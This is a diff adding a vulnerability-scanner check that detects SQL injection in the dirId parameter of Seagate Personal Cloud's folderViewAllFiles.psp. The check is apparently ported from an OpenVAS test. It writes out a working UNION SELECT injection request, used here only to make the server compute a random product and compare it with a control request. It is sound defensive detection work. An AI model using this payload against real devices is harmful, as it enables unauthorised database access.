@@ -1,0 +1,92 @@
+# Seagate Personal Cloud (Media Server < 4.3.19.3) — SQL injection in folderViewAllFiles.psp
+#
+# The dirId parameter of /folderViewAllFiles.psp on the Seagate Media Server is put into a SQLite query unescaped, so
+# a quote and a UNION SELECT change the rows the JSON reply lists.
+#
+# Detection (read-only, QoD 75): GET /folderViewAllFiles.psp?start=0&count=60&url=%2F&dirId='+union+select+null,A*B,null,A*B,null,null+--+'
+# with two random numbers A and B must answer a JSON listing (fields "thumbUrl" and "parentdirId") that contains the
+# product A*B, which only the database computing the injected expression can produce (the request holds the factors,
+# never the product). Control: the same request with a plain numeric dirId must not contain the product.
+#
+# Ported from OpenVAS/Greenbone NVT 2018/seagate/gb_seagate_personalcloud_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: a computed marker instead of dumping the SQLite schema, and a plain-request control.
+uid: e4a27c93-5b18-4d60-8f3e-9a1c6d02b857
+name: "Seagate Personal Cloud folderViewAllFiles.psp SQL injection"
+description: |
+  Detects the SQL injection in the dirId parameter of /folderViewAllFiles.psp of the Seagate Media Server shipped with
+  Seagate Personal Cloud before 4.3.19.3.
+
+  The check sends a UNION SELECT that returns the product of two random numbers in the columns the JSON listing prints.
+  The finding is reported when the reply is a JSON listing (fields thumbUrl and parentdirId) that contains the product,
+  while the same request with a plain numeric dirId does not. Only a computed number is read; no data of the device is
+  extracted or changed.
+cves: []
+severity: medium
+cvss: 6.4
+category: sqli
+confidence_base: 0.30
+tags: [seagate, personal-cloud, media-server, sqli]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ a: rand_int(1000, 9999), b: rand_int(1000, 9999) }
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/folderViewAllFiles.psp?start=0&count=60&url=%2F&dirId='+union+select+null,{{q.a}}*{{q.b}},null,{{q.a}}*{{q.b}},null,null+--+'"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: inj
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/folderViewAllFiles.psp?start=0&count=60&url=%2F&dirId=1"
+    condition: "inj.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let m = "" + (q.a * q.b);
+      let ib = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let cb = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      inj.status == 200 && ctl.status > 0 && ib.contains("\"thumbUrl\"") && ib.contains("\"parentdirId\"") && ib.contains(m) && !cb.contains(m)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "Seagate Personal Cloud folderViewAllFiles.psp SQL injection"
+        description: "The dirId parameter of /folderViewAllFiles.psp on port {{port}} ran an injected UNION SELECT (the product of two random numbers came back in the listing), while a plain request did not contain it: an unauthenticated attacker can read or alter the database of the media server."
+        remediation: "Update the Seagate Personal Cloud firmware to 4.3.19.3 or later and do not expose the device to the internet."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /folderViewAllFiles.psp with an injected UNION SELECT of {{q.a}}*{{q.b}} returned the computed product in the JSON listing on port {{port}}; a plain dirId did not"
